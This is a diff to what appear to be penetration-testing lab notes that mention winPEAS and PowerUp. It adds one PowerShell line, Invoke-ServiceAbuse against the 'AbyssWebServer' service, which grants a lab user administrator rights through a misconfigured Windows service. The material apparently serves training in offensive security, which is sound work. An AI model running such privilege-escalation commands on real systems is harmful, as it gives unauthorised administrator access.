@@ -15,5 +15,10 @@ PEASS-ng:
 winPEASx64.exe
 ```
 
+```powershell
+Invoke-ServiceAbuse -Name 'AbyssWebServer' -UserName 'dcorp\student668' -Verbose
+```
+
 ---
 PowerUp:
+
